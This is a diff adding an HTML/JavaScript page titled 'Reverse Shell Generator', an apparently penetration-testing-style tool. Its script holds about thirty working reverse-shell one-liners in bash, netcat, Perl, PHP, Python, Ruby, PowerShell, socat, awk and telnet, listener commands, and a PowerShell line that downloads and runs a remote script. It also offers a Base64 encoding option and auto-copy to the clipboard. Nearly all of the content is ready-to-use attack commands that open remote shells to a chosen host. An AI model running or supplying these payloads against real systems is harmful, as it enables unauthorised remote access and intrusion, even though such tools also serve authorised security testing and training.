@@ -1,0 +1,293 @@
+<!doctype html>
+<html lang="en">
+<head>
+    <title>Reverse Shell Generator</title>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@4.5.2/dist/css/bootstrap.min.css" rel="stylesheet">
+    <script src="https://code.jquery.com/jquery-3.5.1.slim.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/popper.js@1.16.1/dist/umd/popper.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@4.5.2/dist/js/bootstrap.min.js"></script>
+    <style>.prompt-sign{position:absolute;top:25px;left:40px;pointer-events:none;font-size:1em}.highlighted-parameter{color:#60a5fa;font-weight:700;font-size:1em}.highlighted-warning{color:#ef4444;font-weight:700}.custom-switch label{cursor:pointer;user-select:none}_:-ms-fullscreen,:root body{overflow-y:scroll}#listener-command{border:1px solid rgba(59,130,246,0.3)!important;border-radius:5px;box-shadow:0 4px 20px rgba(0,0,0,.5);background-color:#0f1d35!important;color:#e2e8f0}#reverse-shell-command{border:1px solid rgba(59,130,246,0.3)!important;border-radius:5px;box-shadow:0 4px 20px rgba(0,0,0,.5);background-color:#0f1d35!important;color:#e2e8f0;max-height:20rem}.custom-select{background-color:#1a2d4a;color:#e2e8f0;border-color:#3b82f6}.container{padding:10px;border-radius:20px;box-shadow:0 4px 30px rgba(0,0,0,.6);height:100%!important;background-color:#0a1628!important}h2{color:#e2e8f0;text-align:center}.pre-wrap{white-space:pre-wrap}.card-body{max-height:40rem}body{background-color:#0a1628!important}.card{background-color:#0f1d35!important;border:1px solid rgba(59,130,246,0.15)!important}.card-title{color:#e2e8f0!important}.input-group-text{background-color:#1a2d4a!important;color:#60a5fa!important;border-color:#3b82f6!important}.form-control{background-color:#1a2d4a!important;color:#e2e8f0!important;border-color:#3b82f6!important}.btn-primary{background-color:#3b82f6!important;border-color:#3b82f6!important}.btn-primary:hover{background-color:#2563eb!important;border-color:#2563eb!important}.btn-secondary{background-color:#1a2d4a!important;border-color:#3b82f6!important;color:#60a5fa!important}.list-group-item{background-color:#0f1d35!important;color:#94a3b8!important;border-color:rgba(59,130,246,0.15)!important}.list-group-item.active{background-color:#3b82f6!important;border-color:#3b82f6!important;color:#fff!important}.list-group-item:hover{background-color:#1a2d4a!important;color:#e2e8f0!important}.custom-control-label::before{background-color:#1a2d4a!important;border-color:#3b82f6!important}.custom-control-input:checked~.custom-control-label::before{background-color:#3b82f6!important;border-color:#3b82f6!important}#port-privileges-warning{color:#94a3b8}.toast{background-color:#0f1d35!important;border:1px solid rgba(59,130,246,0.3)!important;color:#e2e8f0!important}</style>
+</head>
+<body class="bg-black">
+    <div class="container d-flex flex-column vh-100">
+        <div class="mb-auto row justify-content-center mt-3 mb-5">
+            <h2 class="rainbow">Reverse Shell Generator</h2>
+        </div>
+        <div class="row">
+            <div class="col-12 col-md-6 mb-4">
+                <div class="card shadow h-100">
+                    <div class="card-body">
+                        <h5 class="card-title mb-0"><b>Configuration</b></h5>
+                        <div class="card-text h-100">
+                            <form class="row justify-content-center align-items-center h-100">
+                                <div class="col-auto mt-4">
+                                    <div class="input-group">
+                                        <div class="input-group-prepend"><span id="ip-label" class="input-group-text">IP</span></div>
+                                        <input id="ip" type="text" class="form-control form-control-lg text-center px-1" size="11" maxlength="15" placeholder="10.10.10.10" aria-label="IP" aria-describedby="ip-label">
+                                    </div>
+                                </div>
+                                <div class="col-auto mt-4">
+                                    <div class="input-group" data-toggle="tooltip">
+                                        <div class="input-group-prepend"><span id="port-label" class="input-group-text">Port</span></div>
+                                        <input id="port" type="text" class="form-control form-control-lg text-center" size="4" maxlength="5" placeholder="9001" aria-label="Port" aria-describedby="port-label">
+                                        <div class="input-group-append">
+                                            <button id="inc-port" class="btn btn-secondary btn-sm" type="button" style="font-size:12px" data-toggle="tooltip" title="Increase port number by one">+1</button>
+                                        </div>
+                                    </div>
+                                </div>
+                                <div id="port-privileges-warning" class="col-12 small text-center" style="visibility:hidden"><span class="highlighted-warning">root</span> privileges required.</div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+            </div>
+            <div class="col-12 col-md-6 mb-4">
+                <div class="card shadow h-100">
+                    <div class="card-body">
+                        <div class="custom-control custom-switch float-right">
+                            <input id="listener-advanced-switch" type="checkbox" class="custom-control-input" checked>
+                            <label for="listener-advanced-switch" class="custom-control-label small pr-2 pb-1" style="padding-top:2px" data-toggle="tooltip" title="Display advanced settings">Advanced</label>
+                        </div>
+                        <h5 class="card-title"><b>Listener</b></h5>
+                        <div class="card-text">
+                            <div class="row justify-content-center">
+                                <div class="col-auto position-relative" style="min-width:300px">
+                                    <pre class="prompt-sign">🚀</pre>
+                                    <pre id="listener-command" class="bg-dark border text-wrap text-break p-4 pl-5 mb-2" style="outline:none;font-size:1em;" contenteditable="true"></pre>
+                                </div>
+                            </div>
+                            <form class="row justify-content-center collapse" id="listener-advanced">
+                                <label for="listener-selection" class="col-auto col-form-label">Type</label>
+                                <div class="col-auto">
+                                    <select class="custom-select" id="listener-selection"></select>
+                                </div>
+                            </form>
+                        </div>
+                        <button id="copy-listener" type="button" class="btn btn-primary float-right" data-toggle="tooltip" title="Copy to clipboard">Copy</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="card shadow mb-5">
+            <div class="card-body">
+                <div class="custom-control custom-switch float-right">
+                    <input id="revshell-advanced-switch" type="checkbox" class="custom-control-input" checked>
+                    <label for="revshell-advanced-switch" class="custom-control-label small pr-2 pb-1" style="padding-top:2px" data-toggle="tooltip" title="Display advanced settings">Advanced</label>
+                </div>
+                <h5 class="card-title"><b>Reverse shell</b></h5>
+                <div class="card-text mt-4">
+                    <div class="row">
+                        <div class="col-12 col-md-3">
+                            <div id="reverse-shell-selection" class="list-group overflow-auto" style="max-height:520px"></div>
+                        </div>
+                        <div class="col-12 col-md-9 d-flex flex-column">
+                            <div class="row flex-grow-1">
+                                <div class="col position-relative">
+                                    <pre class="prompt-sign">🚀</pre>
+                                    <pre id="reverse-shell-command" class="bg-dark border pre-wrap text-break p-4 pl-5" style="outline:none;font-size:1em;" contenteditable="true"></pre>
+                                </div>
+                            </div>
+                            <form class="row justify-content-center collapse" id="revshell-advanced">
+                                <div class="col-auto mr-3">
+                                    <div class="row">
+                                        <label for="shell" class="col-auto col-form-label">Shell</label>
+                                        <div class="col-auto">
+                                            <select id="shell" class="custom-select"></select>
+                                        </div>
+                                    </div>
+                                </div>
+                                <div class="col-auto ml-3">
+                                    <div class="form-group row">
+                                        <label for="encoding" class="col-auto col-form-label">Encoding</label>
+                                        <div class="col-auto">
+                                            <select id="encoding" class="custom-select">
+                                                <option selected>None</option>
+                                                <option>encodeURI</option>
+                                                <option>encodeURIComponent</option>
+                                                <option>Base64</option>
+                                            </select>
+                                        </div>
+                                    </div>
+                                </div>
+                            </form>
+                            <div class="row justify-content-end mr-1">
+                                <div class="custom-control custom-switch mt-2 mr-3" data-toggle="tooltip" title="Auto-copy to clipboard when selecting a new shell type">
+                                    <input id="auto-copy-switch" class="custom-control-input" type="checkbox" checked>
+                                    <label for="auto-copy-switch" class="custom-control-label small pr-2 pb-1" style="padding-top:2px">Auto-copy</label>
+                                </div>
+                                <button id="copy-reverse-shell-command" data-toggle="tooltip" title="Copy to clipboard" type="button" class="btn btn-primary float-right">Copy</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div id="clipboard-toast" class="toast position-fixed text-white" data-delay="1200" style="bottom:16px;left:50%;transform:translateX(-50%);background:rgba(32,32,32,.85)">
+        <div class="toast-body">Copied to clipboard</div>
+    </div>
+    <div id="clipboard-failure-toast" class="toast position-fixed text-white" data-delay="1200" style="bottom:16px;left:50%;transform:translateX(-50%);background:rgba(255,0,0,.85)">
+        <div class="toast-body">Error copying to clipboard</div>
+    </div>
+    <script>
+const rsgData = {
+    listenerCommands: [
+        ['nc', 'nc -lvnp {port}'],
+        ['rlwrap + nc', 'rlwrap nc -lvnp {port}'],
+        ['pwncat', 'python3 -m pwncat -lp {port}'],
+        ['windows ConPty', 'stty raw -echo; (stty size; cat) | nc -lvnp {port}'],
+        ['socat', 'socat -d -d TCP-LISTEN:{port} STDOUT'],
+        ['socat (TTY)', 'socat -d -d file:`tty`,raw,echo=0 TCP-LISTEN:{port}'],
+        ['powercat', 'powercat -l -p {port}']
+    ],
+    shells: ['sh', '/bin/sh', 'bash', '/bin/bash', 'ash', 'bsh', 'csh', 'ksh', 'zsh', 'pdksh', 'tcsh'],
+    reverseShellsCommands: [
+        ['Bash -i', '{shell} -i >& /dev/tcp/{ip}/{port} 0>&1'],
+        ['Bash 196', '0<&196;exec 196<>/dev/tcp/{ip}/{port}; {shell} <&196 >&196 2>&196'],
+        ['Bash read line', 'exec 5<>/dev/tcp/{ip}/{port};cat <&5 | while read line; do $line 2>&5 >&5; done'],
+        ['Bash 5', '{shell} -i 5<> /dev/tcp/{ip}/{port} 0<&5 1>&5 2>&5'],
+        ['Bash udp', '{shell} -i >& /dev/udp/{ip}/{port} 0>&1'],
+        ['nc mkfifo', 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|{shell} -i 2>&1|nc {ip} {port} >/tmp/f'],
+        ['nc -e', 'nc -e {shell} {ip} {port}'],
+        ['nc -c', 'nc -c {shell} {ip} {port}'],
+        ['ncat -e', 'ncat {ip} {port} -e {shell} '],
+        ['ncat udp', 'ncat {ip} {port} -e {shell}'],
+        ['Perl', 'perl -e \'use Socket;$i="{ip}";$p={port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("{shell} -i");};\''],
+        ['Perl no sh', 'perl -MIO -e \'$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,"{port}:{port}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;\''],
+        ['PHP exec', 'php -r \'$sock=fsockopen("{ip}",{port});exec("{shell} -i <&3 >&3 2>&3");\''],
+        ['PHP shell_exec', 'php -r \'$sock=fsockopen("{ip}",{port});shell_exec("{shell} -i <&3 >&3 2>&3");\''],
+        ['PHP system', 'php -r \'$sock=fsockopen("{ip}",{port});system("{shell} -i <&3 >&3 2>&3");\''],
+        ['PHP passthru', 'php -r \'$sock=fsockopen("{ip}",{port});passthru("{shell} -i <&3 >&3 2>&3");\''],
+        ['PHP backtick', 'php -r \'$sock=fsockopen("{ip}",{port});`{shell} -i <&3 >&3 2>&3`;\''],
+        ['PHP popen', 'php -r \'$sock=fsockopen("{ip}",{port});popen("{shell} -i <&3 >&3 2>&3", "r");\''],
+        ['Windows ConPty', 'IEX(IWR https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell {ip} {port}'],
+        ['PowerShell #1', 'powershell -NoP -NonI -W Hidden -Exec Bypass -Command New-Object System.Net.Sockets.TCPClient("{ip}",{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){;$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1 | Out-String );$sendback2=$sendback + "PS " + (pwd).Path + "> ";$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()'],
+        ['PowerShell #2', 'powershell -nop -c "$client=New-Object System.Net.Sockets.TCPClient(\'{ip}\',{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%{0};while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){;$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1 | Out-String );$sendback2=$sendback + \'PS \' + (pwd).Path + \'> \';$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"'],
+        ['PowerShell #3 (Base64)', undefined],
+        ['Python #1', 'export RHOST="{ip}";export RPORT={port};python -c \'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("{shell}")\''],
+        ['Python #2', 'python -c \'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("{ip}",{port}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty;pty.spawn("{shell}")\''],
+        ['Ruby #1', 'ruby -rsocket -e\'f=TCPSocket.open("{ip}",{port}).to_i;exec sprintf("{shell} -i <&%d >&%d 2>&%d",f,f,f)\''],
+        ['Ruby no sh', 'ruby -rsocket -e \'exit if fork;c=TCPSocket.new("{ip}","{port}");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end\''],
+        ['socat #1', 'socat TCP:{ip}:{port} EXEC:{shell}'],
+        ['socat #2 (TTY)', 'socat TCP:{ip}:{port} EXEC:\'bash -li\',pty,stderr,setsid,sigint,sane'],
+        ['awk', 'awk \'BEGIN {s="/inet/tcp/0/{ip}/{port}";while(42){do{printf "shell>"|& s;s|& getline c;if(c){while((c|& getline)>0)print $0|& s;close(c)}} while(c!="exit")close(s)}}\' /dev/null'],
+        ['node.js', 'require(\'child_process\').exec(\'nc -e {shell} {ip} {port}\')'],
+        ['telnet', 'TF=$(mktemp -u);mkfifo $TF && telnet {ip} {port} 0<$TF | {shell} 1>$TF'],
+    ],
+    specialCommands: {
+        'PowerShell payload': '$client=New-Object System.Net.Sockets.TCPClient("{ip}",{port});$stream=$client.GetStream();[byte[]]$bytes=0..65535|%%{0};while(($i=$stream.Read($bytes,0,$bytes.Length))-ne 0){;$data=(New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i);$sendback=(iex $data 2>&1 | Out-String );$sendback2=$sendback + "PS " + (pwd).Path + "> ";$sendbyte=([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()'
+    }
+};
+    </script>
+    <script>
+const rsg = {
+    currentCommandType: 'Bash -i',
+    copyToClipboard: function(text) {
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+            navigator.clipboard.writeText(text);
+            $('#clipboard-toast').toast('show');
+        } else if (window.clipboardData && window.clipboardData.setData) {
+            window.clipboardData.setData('Text', text);
+            $('#clipboard-toast').toast('show');
+        } else {
+            $('#clipboard-failure-toast').toast('show');
+        }
+    },
+    escapeHTML: function(text) { return String(text).replace(/</g, '&lt;').replace(/>/g, '&gt;'); },
+    getIP: function() { return $('#ip').val() || $('#ip').attr('placeholder'); },
+    getPort: function() { return Number($('#port').val() || $('#port').attr('placeholder')); },
+    getReverseShellCommand: function() {
+        return rsgData.reverseShellsCommands.filter(function(d) { return d[0] === rsg.currentCommandType; })[0][1];
+    },
+    highlightParameters: function(text, encoder) {
+        var params = ['{ip}', '{port}', '{shell}', encodeURI('{ip}'), encodeURI('{port}'), encodeURI('{shell}')];
+        params.forEach(function(p) { if (encoder) p = encoder(p); text = text.replace(p, '<span class="highlighted-parameter">' + p + '</span>'); });
+        return text;
+    },
+    init: function() { rsg.initListenerSelection(); rsg.initShells(); rsg.initReverseShellSelection(); },
+    initListenerSelection: function() {
+        rsgData.listenerCommands.forEach(function(d, i) {
+            $('#listener-selection').append($('<option>', { text: d[0], value: d[1], selected: i === 0, class: 'listener-option' }));
+        });
+    },
+    initShells: function() {
+        rsgData.shells.forEach(function(s, i) {
+            $('#shell').append($('<option>', { text: s, selected: i === 0, class: 'shell-option' }));
+        });
+    },
+    initReverseShellSelection: function() {
+        rsgData.reverseShellsCommands.forEach(function(d) {
+            var el = $('<a>', { href: '#', text: d[0], 'class': 'list-group-item', click: function(e) {
+                rsg.currentCommandType = d[0];
+                rsg.updateReverseShellSelection();
+                rsg.updateReverseShellCommand();
+                if ($('#auto-copy-switch').prop('checked')) rsg.copyToClipboard($('#reverse-shell-command').text());
+                e.preventDefault();
+            }});
+            setTimeout(function() { el.addClass('list-group-item-action'); }, 0);
+            $('#reverse-shell-selection').append(el);
+        });
+    },
+    insertParameters: function(command, encoder) {
+        return command.replace(encoder('{ip}'), rsg.escapeHTML(encoder(rsg.getIP())))
+            .replace(encoder('{port}'), encoder(String(rsg.getPort())))
+            .replace(encoder('{shell}'), encoder($('#shell').val()));
+    },
+    update: function() { rsg.updateListenerCommand(); rsg.updateReverseShellSelection(); rsg.updateReverseShellCommand(); },
+    updateListenerCommand: function() {
+        var command = $('#listener-selection').val();
+        command = rsg.highlightParameters(command);
+        command = command.replace('{port}', rsg.getPort());
+        if (rsg.getPort() < 1024) {
+            $('#port-privileges-warning').css('visibility', 'visible');
+            command = '<span class="highlighted-warning">sudo</span> ' + command;
+        } else {
+            $('#port-privileges-warning').css('visibility', 'hidden');
+        }
+        $('#listener-command').html(command);
+    },
+    updateReverseShellSelection: function() {
+        $('.list-group-item.active').removeClass('active');
+        $('.list-group-item').filter(function() { return $(this).text() === rsg.currentCommandType; }).addClass('active');
+    },
+    updateReverseShellCommand: function() {
+        var command;
+        if (rsg.currentCommandType === 'PowerShell #3 (Base64)') {
+            var encoder = function(t) { return t; };
+            var payload = rsg.insertParameters(rsgData.specialCommands['PowerShell payload'], encoder);
+            command = "powershell -e " + btoa(payload);
+        } else {
+            command = rsg.getReverseShellCommand();
+        }
+        var encoding = $('#encoding').val();
+        if (encoding === 'Base64') {
+            command = btoa(command);
+        } else {
+            function encoder(s) { return (encoding === 'encodeURI' || encoding === 'encodeURIComponent') ? window[encoding](s) : s; }
+            command = rsg.insertParameters(rsg.highlightParameters(encoder(command), encoder), encoder);
+        }
+        $('#reverse-shell-command').html(command);
+    },
+    updateSwitchStates: function() {
+        $('#listener-advanced').collapse($('#listener-advanced-switch').prop('checked') ? 'show' : 'hide');
+        $('#revshell-advanced').collapse($('#revshell-advanced-switch').prop('checked') ? 'show' : 'hide');
+    }
+};
+
+$('#shell, #encoding').on('change', function() { rsg.updateReverseShellCommand(); });
+$('#inc-port').on('click', function() { $('#port').val(rsg.getPort() + 1); rsg.update(); });
+$('#listener-advanced-switch, #revshell-advanced-switch').on('change', rsg.updateSwitchStates);
+setInterval(rsg.updateSwitchStates, 500);
+$('#copy-listener').on('click', function() { rsg.copyToClipboard($('#listener-command').text()); });
+$('#copy-reverse-shell-command').on('click', function() { rsg.copyToClipboard($('#reverse-shell-command').text()); });
+$('#ip, #port').on('input', rsg.update);
+$('#listener-selection').on('change', rsg.updateListenerCommand);
+
+$(document).ready(function() { rsg.init(); rsg.update(); });
+$(function() { $('[data-toggle="tooltip"]').tooltip(); });
+    </script>
+
+</body>
+</html>
